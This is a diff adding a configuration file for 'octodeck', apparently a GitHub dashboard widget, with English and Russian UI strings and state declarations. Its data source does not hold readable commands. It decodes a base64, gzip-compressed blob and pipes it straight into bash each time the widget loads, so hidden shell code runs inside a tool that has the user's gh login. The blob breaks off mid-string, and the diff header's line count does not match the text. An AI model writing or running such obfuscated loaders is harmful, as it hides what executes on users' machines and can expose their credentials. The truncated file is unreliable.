@@ -1,0 +1,3058 @@
+widget "octodeck" {
+  meta { owl: 24; description: "GitHub control deck: inbox, review requests, repositories, Actions and profile on a home tile and full screen"; version: "0.4.0"; license: "MIT"; category: "dev" }
+  size: 6x3
+  minSize: 3x2
+  background: hudTheme == 1 ? #f2ece0 : hudTheme == 2 ? #060405 : transparent
+  fps: (modes ?? {}).saver == true ? 10 : 30
+  requires { pacman: ["github-cli", "jq", "gzip"] }
+
+  strings {
+    en {
+      titleDeck: "GitHub deck"; titleInbox: "Inbox"; titleRepos: "Repositories"; titleYou: "You"; titleSettings: "Settings"
+      navDeck: "Deck"; navInbox: "Inbox"; navRepos: "Repos"; navYou: "You"
+      titleConfirm: "Confirm"; titleComment: "New comment"; titleApprove: "Approve review"; titleRequest: "Request changes"
+      titleIssue: "New issue"; titleRelease: "New release"; titleRepo: "New repository"; titleBio: "Edit bio"; titleStatus: "Set status"
+      loading: "Loading…"; refresh: "Refresh"; updated: "Updated"; saved: "cached"; error: "Something went wrong"; done: "Done"
+      now: "now"; m: "m"; h: "h"; d: "d"; cancel: "Cancel"; save: "Save"; post: "Post"; submit: "Submit"; create: "Create"; publish: "Publish"
+      initial: s => upper(sub(trim(s ?? ""), 0, 1))
+      rel: (ts, now, dateStr) => ts == null || ts <= 0 ? "" : (now - ts) < 60 ? str.now : (now - ts) < 3600 ? "${floor((now - ts) / 60)}m" : (now - ts) < 86400 ? "${floor((now - ts) / 3600)}h" : (now - ts) < 604800 ? "${floor((now - ts) / 86400)}d" : dateStr
+      open: "Open"; openGithub: "Open on GitHub"; retry: "Retry"; clear: "Clear"; search: "Search"; openProfile: "GitHub profile"
+      detailLoading: "Loading discussion…"; detailComments: "Comments"; detailNoComments: "No comments yet"; detailNoBody: "No description."
+      dtabFiles: "Files"; dtabChecks: "Checks"; dtabCommits: "Commits"; dtabThreads: "Threads"
+      detailNoFiles: "No changed files loaded"; detailNoChecks: "No checks reported"; detailNoCommits: "No commits loaded"; detailNoThreads: "No review threads"; detailNoPatch: "Diff is empty, binary or too large"
+      resolvedLabel: "Resolved"; unresolvedLabel: "Open"; outdatedLabel: "Outdated"; replyThread: "Reply"; resolveThread: "Resolve"; unresolveThread: "Unresolve"
+      threadResolvedMsg: "Thread resolved"; threadReopenedMsg: "Thread reopened"
+      closeItem: "Close"; reopenItem: "Reopen"; stateOpen: "Open"; stateClosed: "Closed"; stateMerged: "Merged"
+      closing: "Closed on GitHub"; reopening: "Reopened on GitHub"; kindPr: "PR"; kindIssue: "Issue"
+      confirmClose: (kind, repo, n) => "Close ${kind == "pr" ? "PR" : "issue"} ${repo}#${n}?"; confirmReopen: (kind, repo, n) => "Reopen ${kind == "pr" ? "PR" : "issue"} ${repo}#${n}?"
+      hello: name => name != "" ? "Welcome back, ${name}" : "Welcome back"; deckSub: "Your GitHub pulse, at a glance."
+      statInbox: "Inbox"; statReviews: "Reviews"; statPrs: "My PRs"; statWatch: "Watchlist"
+      nextMoves: "Next moves"; noMoves: "Inbox zero"; noMovesHint: "Nothing is waiting for your review or reply."
+      reviewRequests: "Review requests"; recentUnread: "Unread"; myPrs: "My pull requests"; watchlist: "Watchlist"; seeAll: "See all"
+      pinnedRepos: "Pinned repositories"; findRepos: "Find repos"
+      pinHint: "Pin repositories in the Repositories tab to see their pulse here."
+      noWatch: "No pinned repositories yet"; watchHint: "Open Repositories to pin your first repo."
+      watchLoading: "Loading pinned repositories…"; watchPartial: "Some pinned repositories are still loading or unavailable."
+      watchFull: "Watchlist is full (12 repos). Unpin one first."
+      connectTitle: "Connect GitHub"; connectBody: "octodeck reads and updates GitHub through the gh CLI you are signed in with. Your token stays in gh."
+      needGh: "Install the github-cli, jq and gzip packages, then tap Refresh."; signIn: "Sign in with gh"; signedIn: "I've signed in — refresh"
+      connectHint: "gh asks how to sign in inside the terminal; come back and tap Refresh when done."; connectError: "GitHub request failed"; cached: "cached"
+      staleWarning: "Showing cached GitHub data; refresh failed:"
+      secNotifications: "Notifications"; secReviews: "Review requests"; secPrs: "My PRs"; secIssues: "Issues"; secMine: "Mine"
+      markAll: "Mark all read"; markRead: "Mark read"; comment: "Comment"; approve: "Approve"; requestChanges: "Request changes"; merge: "Merge"; review: "Review"
+      noNotifs: "No unread notifications"; noNotifsHint: "You're all caught up."; noReviews: "No reviews requested"
+      noReviewsHint: "Pull requests asking for your review appear here."; noPrs: "No open pull requests"; noPrsHint: "Pull requests you open show up here."
+      noIssues: "No assigned issues"; noIssuesHint: "Issues assigned to you show up here."
+      reason: r => r == "review_requested" ? "review requested" : r == "mention" ? "mentioned" : r == "author" ? "your PR" : r == "comment" ? "comment" : r == "assign" ? "assigned" : r == "team_mention" ? "team mention" : r == "state" ? "state change" : r == "subscribed" ? "subscribed" : r == "ci_activity" ? "CI activity" : r == "invitation" ? "invitation" : replace(r, "_", " ")
+      markingRead: "Marked as read"; markingAll: "All notifications marked read"; commenting: "Comment posted"; approving: "Review approved"
+      requesting: "Changes requested"; merging: "Pull request merged"; rerunning: "Workflow rerun started"; starring: "Repository starred"
+      unstarring: "Star removed"; watching: "Watching repository"; unwatching: "Stopped watching"; creatingIssue: "Issue created"
+      creatingRelease: "Release created"; creatingRepo: "Repository created"; bioSaved: "Bio saved"; statusSaved: "Status updated"
+      searchRepos: "Search GitHub repositories"; searchPlaceholder: "owner/name or keywords"; addRepo: "Pin by owner/name"; add: "Pin"
+      pin: "Pin"; pinned: "Pinned"; unpin: "Unpin"; watchingState: "Watching"; watchGh: "Watch"; unwatchGh: "Unwatch"
+      star: "Star"; starredState: "Starred"; unstar: "Unstar"; searchFailed: "Search failed"; searching: "Searching GitHub…"
+      noReposFound: "No repositories found"; noReposFoundHint: "Try another search."; results: "Results"
+      tapToPin: "Tap a result to pin or unpin it."; badRepo: "Use owner/name, like octodeck/lab."; repoPinned: "Repository pinned"; repoUnpinned: "Repository unpinned"
+      noWatchHint: "Pin repos by owner/name or search GitHub below."; filterRepos: "Filter pinned repos"; noPinnedMatch: "No pinned repositories match."
+      overview: "Overview"; issuesTab: "Issues"; prsTab: "PRs"; actionsTab: "Actions"; releasesTab: "Releases"
+      newIssue: "New issue"; newRelease: "New release"; noRepoIssues: "No open issues"; noRepoPrs: "No open pull requests"
+      noRuns: "No workflow runs"; noRunsHint: "Recent Actions runs appear here."; noReleases: "No releases yet"; noReleasesHint: "Published releases appear here."
+      runSuccess: "passed"; runFailure: "failed"; runRunning: "running"; runCancelled: "cancelled"; runSkipped: "skipped"; runQueued: "queued"
+      rerun: "Rerun failed"; rerunAll: "Rerun all"; branch: "branch"; forks: "forks"; stars: "stars"; openIssues: "open issues"; openPrs: "open PRs"
+      latestRelease: "Latest release"; noRelease: "No releases yet"; viewOnGithub: "View on GitHub"; copyUrl: "Copy URL"; urlCopied: "Repository URL copied"
+      private: "private"; archived: "archived"; public: "public"; ciSuccess: "CI passed"; ciFailure: "CI failed"; ciPending: "CI running"; ciNone: "no CI"
+      repoLoading: "Loading repository…"; draft: "draft"; mergeable: "mergeable"; conflict: "conflict"; checking: "checking"
+      decision: d => d == "APPROVED" ? "approved" : d == "CHANGES_REQUESTED" ? "changes requested" : d == "REVIEW_REQUIRED" ? "review required" : ""
+      runLabel: c => c == "success" ? "passed" : c == "failure" ? "failed" : c == "cancelled" ? "cancelled" : c == "skipped" ? "skipped" : c == "timed_out" ? "timed out" : c == "action_required" ? "action required" : c != "" && c != null ? "running" : ""
+      ciLabel: c => c == "success" ? "CI passed" : c == "failure" || c == "error" ? "CI failed" : c == "pending" || c == "expected" ? "CI running" : "no CI"
+      prMeta: (a, d, f) => "+${a} −${d} · ${f} files"; issueComments: n => n == 1 ? "1 comment" : "${n} comments"
+      followers: "followers"; following: "following"; publicRepos: "public repos"; totalContrib: "contributions"
+      currentStreak: "current streak"; longestStreak: "longest streak"; activeDays: "active days"; contributions: "Contributions"
+      languagesTitle: "Top languages"; topReposTitle: "Popular repositories"; editBio: "Edit bio"; setStatus: "Set status"
+      noBio: "No bio yet"; noStatus: "No status set"; yourBio: "Bio"; yourStatus: "Status"
+      commentPh: "Write a comment…"; approvePh: "Leave a message (optional)"; requestPh: "Explain what needs changing"
+      issueTitle: "Title"; issueBody: "Description (optional)"; issueTitlePh: "Issue title"; issueBodyPh: "Describe the issue…"
+      releaseTag: "Tag"; releaseTagPh: "v1.2.0"; releaseTitle: "Release title (optional)"; releaseNotes: "Release notes (optional)"; releaseNotesPh: "What changed? Leave empty to generate notes."
+      repoName: "Repository name"; repoNamePh: "my-new-repo"; repoDesc: "Description (optional)"; repoDescPh: "What is this repository for?"
+      privateRepo: "Private"; publicRepo: "Public"; bioPh: "Tell people what you build"; statusMessagePh: "What's happening?"
+      statusEmoji: "Emoji (optional)"; statusEmojiPh: "🛠️"; statusClearHint: "Leave both fields empty to clear your status."
+      needComment: "Write a comment first."; needBody: "Explain what needs changing."; needTitle: "Add a title first."
+      needTag: "Use a valid tag, like v1.2.0."; needRepoName: "Use letters, digits, dots, dashes or underscores."; needStatus: "Add a status message first."
+      badSelection: "That item is no longer valid. Refresh and try again."; invalidRepo: "That repository name is not valid."; unknownAction: "Action is not available."
+      confirmNote: "This changes GitHub right away."; confirm: "Confirm"
+      confirmMerge: (r, n) => "Squash-merge ${r}#${n}?"; confirmRerun: (r, t) => "Rerun failed jobs of ${t} in ${r}?"; confirmRerunAll: (r, t) => "Rerun all jobs of ${t} in ${r}?"
+      confirmCreateIssue: (r, t) => "Create issue in ${r}: ${t}?"; confirmCreateRelease: (r, t) => "Publish release ${t} in ${r}?"
+      confirmCreateRepo: n => "Create repository ${n} on GitHub?"; pre: "pre-release"; connected: "connected"
+      scopeMissing: "Notifications scope is missing; some inbox actions may fail. Add it with gh auth refresh."
+      account: "Account"; settingsAuth: "GitHub sign-in"; addScopes: "Add notifications & profile scopes"
+      scopesHint: "Bio and status edits need the user scope; notifications work best with notifications. Opens gh auth refresh in a terminal."
+      refreshNow: "Refresh data"; openNotifs: "Open notifications on GitHub"; signInAgain: "Sign in or switch account"; signOut: "Sign out of gh"
+      about: "About"; aboutBody: "octodeck 0.4.0 · MIT · GitHub control deck widget built with OWL"; rateLimit: "API quota"
+      tileKicker: "GITHUB OPS // CONTROL"; tileLive: "FEED LIVE"; tileCache: "CACHE"; tileNoLink: "NO LINK"; tileSyncing: "SYNCING"
+      tileConnectHint: "TAP TO CONNECT GITHUB"; tileSyncHint: "READING GITHUB…"; tilePinHint: "PIN REPOS IN THE DECK"
+      themeStd: "STD"; themePaper: "PAPER"; themeAmber: "AMBER"
+      themeTitle: "Interface palette"; themeBody: "STD follows the launcher theme. PAPER and AMBER are fixed control-deck palettes."
+      back: "Back"; openDeck: "Open deck"
+      rateValue: (r, l) => "${r} / ${l} remaining"; dataWarnings: "Some GitHub data could not be loaded:"
+      settingsData: "Data & privacy"; settingsDataBody: "All GitHub data comes through the gh CLI. octodeck never stores your token; the last snapshot is cached at ~/.cache/octodeck/dash.json."
+      terminalHint: "Runs in the terminal."; signInHint: "gh will prompt for login in the terminal."; signOutHint: "Removes the gh token from this machine. octodeck keeps no token."
+    }
+    ru {
+      titleDeck: "GitHub-дека"; titleInbox: "Инбокс"; titleRepos: "Репозитории"; titleYou: "Профиль"; titleSettings: "Настройки"
+      navDeck: "Дека"; navInbox: "Инбокс"; navRepos: "Репо"; navYou: "Профиль"
+      titleConfirm: "Подтверждение"; titleComment: "Новый комментарий"; titleApprove: "Одобрить ревью"; titleRequest: "Запросить изменения"
+      titleIssue: "Новый issue"; titleRelease: "Новый релиз"; titleRepo: "Новый репозиторий"; titleBio: "Изменить био"; titleStatus: "Установить статус"
+      loading: "Загрузка…"; refresh: "Обновить"; updated: "Обновлено"; saved: "кэш"; error: "Что-то пошло не так"; done: "Готово"
+      now: "сейчас"; m: "м"; h: "ч"; d: "д"; cancel: "Отмена"; save: "Сохранить"; post: "Отправить"; submit: "Отправить"; create: "Создать"; publish: "Опубликовать"
+      initial: s => upper(sub(trim(s ?? ""), 0, 1))
+      rel: (ts, now, dateStr) => ts == null || ts <= 0 ? "" : (now - ts) < 60 ? str.now : (now - ts) < 3600 ? "${floor((now - ts) / 60)}м" : (now - ts) < 86400 ? "${floor((now - ts) / 3600)}ч" : (now - ts) < 604800 ? "${floor((now - ts) / 86400)}д" : dateStr
+      open: "Открыть"; openGithub: "Открыть на GitHub"; retry: "Повторить"; clear: "Очистить"; search: "Найти"; openProfile: "Профиль GitHub"
+      detailLoading: "Загружаем обсуждение…"; detailComments: "Комментарии"; detailNoComments: "Комментариев пока нет"; detailNoBody: "Без описания."
+      dtabFiles: "Файлы"; dtabChecks: "Проверки"; dtabCommits: "Коммиты"; dtabThreads: "Треды"
+      detailNoFiles: "Файлы не загружены"; detailNoChecks: "Проверок нет"; detailNoCommits: "Коммиты не загружены"; detailNoThreads: "Нет тредов ревью"; detailNoPatch: "Diff пуст, бинарный или слишком большой"
+      resolvedLabel: "Разрешён"; unresolvedLabel: "Открыт"; outdatedLabel: "Устарел"; replyThread: "Ответить"; resolveThread: "Разрешить"; unresolveThread: "Переоткрыть"
+      threadResolvedMsg: "Тред разрешён"; threadReopenedMsg: "Тред переоткрыт"
+      closeItem: "Закрыть"; reopenItem: "Переоткрыть"; stateOpen: "Открыто"; stateClosed: "Закрыто"; stateMerged: "Слит"
+      closing: "Закрыто на GitHub"; reopening: "Переоткрыто на GitHub"; kindPr: "PR"; kindIssue: "Issue"
+      confirmClose: (kind, repo, n) => "Закрыть ${kind == "pr" ? "PR" : "issue"} ${repo}#${n}?"; confirmReopen: (kind, repo, n) => "Переоткрыть ${kind == "pr" ? "PR" : "issue"} ${repo}#${n}?"
+      hello: name => name != "" ? "С возвращением, ${name}" : "С возвращением"; deckSub: "Пульс GitHub под рукой."
+      statInbox: "Инбокс"; statReviews: "Ревью"; statPrs: "Мои PR"; statWatch: "Вотчлист"
+      nextMoves: "Что дальше"; noMoves: "Всё разобрано"; noMovesHint: "Ничего не ждёт вашего ревью или ответа."
+      reviewRequests: "Запросы на ревью"; recentUnread: "Непрочитанные"; myPrs: "Мои пул-реквесты"; watchlist: "Вотчлист"; seeAll: "Все"
+      pinnedRepos: "Закреплённые репозитории"; findRepos: "Найти репозитории"
+      pinHint: "Закрепите репозитории во вкладке «Репозитории», чтобы видеть их пульс здесь."
+      noWatch: "Пока нет закреплённых репозиториев"; watchHint: "Откройте «Репозитории», чтобы закрепить первый репозиторий."
+      watchLoading: "Загружаем закреплённые репозитории…"; watchPartial: "Часть закреплённых репозиториев ещё загружается или недоступна."
+      watchFull: "В вотчлисте уже 12 репозиториев — сначала открепите один."
+      connectTitle: "Подключить GitHub"; connectBody: "octodeck читает и меняет GitHub через gh CLI, под которым вы вошли. Токен остаётся в gh."
+      needGh: "Установите пакеты github-cli, jq и gzip, затем нажмите «Обновить»."; signIn: "Войти через gh"; signedIn: "Я вошёл — обновить"
+      connectHint: "gh спросит в терминале, как войти; вернитесь и нажмите «Обновить»."; connectError: "Запрос к GitHub не удался"; cached: "кэш"
+      staleWarning: "Показаны кэшированные данные; обновить не удалось:"
+      secNotifications: "Уведомления"; secReviews: "Запросы на ревью"; secPrs: "Мои PR"; secIssues: "Issues"; secMine: "Моё"
+      markAll: "Прочитать все"; markRead: "Прочитать"; comment: "Комментировать"; approve: "Одобрить"; requestChanges: "Изменения"; merge: "Слить"; review: "Ревью"
+      noNotifs: "Нет непрочитанных уведомлений"; noNotifsHint: "Вы всё прочитали."; noReviews: "Нет запросов на ревью"
+      noReviewsHint: "Здесь появятся PR, ожидающие вашего ревью."; noPrs: "Нет открытых PR"; noPrsHint: "Здесь появятся ваши открытые PR."
+      noIssues: "Нет назначенных issues"; noIssuesHint: "Здесь появятся назначенные вам issues."
+      reason: r => r == "review_requested" ? "просят ревью" : r == "mention" ? "упомянули" : r == "author" ? "ваш PR" : r == "comment" ? "комментарий" : r == "assign" ? "назначено" : r == "team_mention" ? "упоминание команды" : r == "state" ? "статус" : r == "subscribed" ? "подписка" : r == "ci_activity" ? "CI" : r == "invitation" ? "приглашение" : replace(r, "_", " ")
+      markingRead: "Отмечено прочитанным"; markingAll: "Все уведомления прочитаны"; commenting: "Комментарий отправлен"; approving: "Ревью одобрено"
+      requesting: "Изменения запрошены"; merging: "PR слит"; rerunning: "Перезапуск запущен"; starring: "Звезда поставлена"
+      unstarring: "Звезда убрана"; watching: "Слежение включено"; unwatching: "Слежение отключено"; creatingIssue: "Issue создан"
+      creatingRelease: "Релиз создан"; creatingRepo: "Репозиторий создан"; bioSaved: "Био сохранено"; statusSaved: "Статус обновлён"
+      searchRepos: "Поиск репозиториев GitHub"; searchPlaceholder: "owner/name или ключевые слова"; addRepo: "Закрепить по owner/name"; add: "Закрепить"
+      pin: "Закрепить"; pinned: "Закреплён"; unpin: "Открепить"; watchingState: "Слежу"; watchGh: "Следить"; unwatchGh: "Не следить"
+      star: "В звезду"; starredState: "В звёздах"; unstar: "Убрать звезду"; searchFailed: "Поиск не удался"; searching: "Ищем на GitHub…"
+      noReposFound: "Репозитории не найдены"; noReposFoundHint: "Попробуйте другой запрос."; results: "Результаты"
+      tapToPin: "Нажмите на результат, чтобы закрепить или открепить его."; badRepo: "Укажите owner/name, например octodeck/lab."; repoPinned: "Репозиторий закреплён"; repoUnpinned: "Репозиторий откреплён"
+      noWatchHint: "Закрепляйте репозитории по owner/name или через поиск GitHub ниже."; filterRepos: "Фильтр закреплённых"; noPinnedMatch: "Ни один закреплённый репозиторий не подходит."
+      overview: "Обзор"; issuesTab: "Issues"; prsTab: "PR"; actionsTab: "Actions"; releasesTab: "Релизы"
+      newIssue: "Новый issue"; newRelease: "Новый релиз"; noRepoIssues: "Нет открытых issues"; noRepoPrs: "Нет открытых PR"
+      noRuns: "Нет запусков workflow"; noRunsHint: "Здесь появятся последние запуски Actions."; noReleases: "Релизов пока нет"; noReleasesHint: "Здесь появятся опубликованные релизы."
+      runSuccess: "успешно"; runFailure: "ошибка"; runRunning: "идёт"; runCancelled: "отменён"; runSkipped: "пропущен"; runQueued: "в очереди"
+      rerun: "Перезапустить"; rerunAll: "Перезапустить все"; branch: "ветка"; forks: "форков"; stars: "звёзд"; openIssues: "открытых issues"; openPrs: "открытых PR"
+      latestRelease: "Последний релиз"; noRelease: "Релизов пока нет"; viewOnGithub: "Открыть на GitHub"; copyUrl: "Копировать URL"; urlCopied: "URL репозитория скопирован"
+      private: "приватный"; archived: "архив"; public: "публичный"; ciSuccess: "CI прошёл"; ciFailure: "CI упал"; ciPending: "CI идёт"; ciNone: "нет CI"
+      repoLoading: "Загружаем репозиторий…"; draft: "черновик"; mergeable: "можно слить"; conflict: "конфликт"; checking: "проверка"
+      decision: d => d == "APPROVED" ? "одобрено" : d == "CHANGES_REQUESTED" ? "нужны правки" : d == "REVIEW_REQUIRED" ? "нужно ревью" : ""
+      runLabel: c => c == "success" ? "успешно" : c == "failure" ? "ошибка" : c == "cancelled" ? "отменён" : c == "skipped" ? "пропущен" : c == "timed_out" ? "таймаут" : c == "action_required" ? "нужно действие" : c != "" && c != null ? "идёт" : ""
+      ciLabel: c => c == "success" ? "CI прошёл" : c == "failure" || c == "error" ? "CI упал" : c == "pending" || c == "expected" ? "CI идёт" : "нет CI"
+      prMeta: (a, d, f) => "+${a} −${d} · ${f} файлов"; issueComments: n => n == 1 ? "1 комментарий" : "${n} комментариев"
+      followers: "подписчиков"; following: "подписок"; publicRepos: "публичных репо"; totalContrib: "вклада"
+      currentStreak: "серия сейчас"; longestStreak: "лучшая серия"; activeDays: "активных дней"; contributions: "Вклад"
+      languagesTitle: "Топ языков"; topReposTitle: "Популярные репозитории"; editBio: "Изменить био"; setStatus: "Установить статус"
+      noBio: "Био пока нет"; noStatus: "Статус не установлен"; yourBio: "Био"; yourStatus: "Статус"
+      commentPh: "Напишите комментарий…"; approvePh: "Сообщение (необязательно)"; requestPh: "Опишите, что нужно исправить"
+      issueTitle: "Заголовок"; issueBody: "Описание (необязательно)"; issueTitlePh: "Заголовок issue"; issueBodyPh: "Опишите issue…"
+      releaseTag: "Тег"; releaseTagPh: "v1.2.0"; releaseTitle: "Название релиза (необязательно)"; releaseNotes: "Заметки релиза (необязательно)"; releaseNotesPh: "Что изменилось? Пусто — сгенерировать заметки."
+      repoName: "Имя репозитория"; repoNamePh: "my-new-repo"; repoDesc: "Описание (необязательно)"; repoDescPh: "Зачем этот репозиторий?"
+      privateRepo: "Приватный"; publicRepo: "Публичный"; bioPh: "Расскажите, что вы делаете"; statusMessagePh: "Чем занимаетесь?"
+      statusEmoji: "Эмодзи (необязательно)"; statusEmojiPh: "🛠️"; statusClearHint: "Оставьте оба поля пустыми, чтобы сбросить статус."
+      needComment: "Сначала напишите комментарий."; needBody: "Опишите, что нужно исправить."; needTitle: "Сначала добавьте заголовок."
+      needTag: "Укажите корректный тег, например v1.2.0."; needRepoName: "Используйте буквы, цифры, точки, дефисы или подчёркивания."; needStatus: "Сначала добавьте текст статуса."
+      badSelection: "Элемент больше не актуален. Обновите и попробуйте снова."; invalidRepo: "Некорректное имя репозитория."; unknownAction: "Действие недоступно."
+      confirmNote: "Это сразу изменит состояние на GitHub."; confirm: "Подтвердить"
+      confirmMerge: (r, n) => "Слить ${r}#${n} squash-коммитом?"; confirmRerun: (r, t) => "Перезапустить упавшие задачи ${t} в ${r}?"; confirmRerunAll: (r, t) => "Перезапустить все задачи ${t} в ${r}?"
+      confirmCreateIssue: (r, t) => "Создать issue в ${r}: ${t}?"; confirmCreateRelease: (r, t) => "Опубликовать релиз ${t} в ${r}?"
+      confirmCreateRepo: n => "Создать репозиторий ${n} на GitHub?"; pre: "пре-релиз"; connected: "подключено"
+      scopeMissing: "Не хватает scope notifications; часть действий инбокса может не сработать. Добавьте его через gh auth refresh."
+      account: "Аккаунт"; settingsAuth: "Вход в GitHub"; addScopes: "Добавить права notifications и profile"
+      scopesHint: "Для био и статуса нужен scope user, для уведомлений — notifications. Откроет gh auth refresh в терминале."
+      refreshNow: "Обновить данные"; openNotifs: "Уведомления на GitHub"; signInAgain: "Войти или сменить аккаунт"; signOut: "Выйти из gh"
+      about: "О виджете"; aboutBody: "octodeck 0.4.0 · MIT · GitHub-пульт-виджет на OWL"; rateLimit: "Лимит API"
+      tileKicker: "GITHUB OPS // КОНТРОЛЬ"; tileLive: "ПОТОК"; tileCache: "КЭШ"; tileNoLink: "НЕТ СВЯЗИ"; tileSyncing: "СИНХРОНИЗАЦИЯ"
+      tileConnectHint: "НАЖМИТЕ, ЧТОБЫ ПОДКЛЮЧИТЬ GITHUB"; tileSyncHint: "ЧИТАЕМ GITHUB…"; tilePinHint: "ЗАКРЕПИТЕ РЕПО В ДЕКЕ"
+      themeStd: "СТД"; themePaper: "БУМАГА"; themeAmber: "ЯНТАРЬ"
+      themeTitle: "Палитра интерфейса"; themeBody: "СТД следует теме лаунчера. БУМАГА и ЯНТАРЬ — фиксированные палитры пульта."
+      back: "Назад"; openDeck: "Открыть пульт"
+      rateValue: (r, l) => "осталось ${r} / ${l}"; dataWarnings: "Часть данных GitHub не загрузилась:"
+      settingsData: "Данные и приватность"; settingsDataBody: "Все данные идут через gh CLI. octodeck не хранит токен; последний снимок кэшируется в ~/.cache/octodeck/dash.json."
+      terminalHint: "Выполняется в терминале."; signInHint: "gh запросит вход в терминале."; signOutHint: "Удалит токен gh с этой машины. octodeck токен не хранит."
+    }
+  }
+
+  state tab = "deck" persist
+  state selRepo = "" persist
+  state rsec = "overview" persist
+  state isect = "notif" persist
+  state watch = [] persist
+  state q = "" persist
+  state searchQ = ""
+  state searchText = ""
+  state addRepo = ""
+  state act = ""
+  state confirm = ""
+  state confirmLabel = ""
+  state out = ""
+  state outLabel = ""
+  state warn = ""
+  state sheet = ""
+  state draft = ""
+  state draft2 = ""
+  state draft3 = ""
+  state newPrivate = true
+  state ctxRepo = ""
+  state ctxNum = 0
+  state ctxKind = ""
+  state ctxLabel = ""
+  state ctxMode = ""
+  state detailKind = ""
+  state detailRepo = ""
+  state detailNum = 0
+  state dtab = "overview"
+  state dfile = ""
+  state ctxThread = ""
+  state demo = false
+  state hudTheme = 0 persist
+  state pressKey = ""
+  state spin = 0
+
+  source modes = android.modes
+  source now = clock every 1m
+  source dash = cmd("base64 -d <<'OCTO_DASH' | gzip -d | bash -s --\n" + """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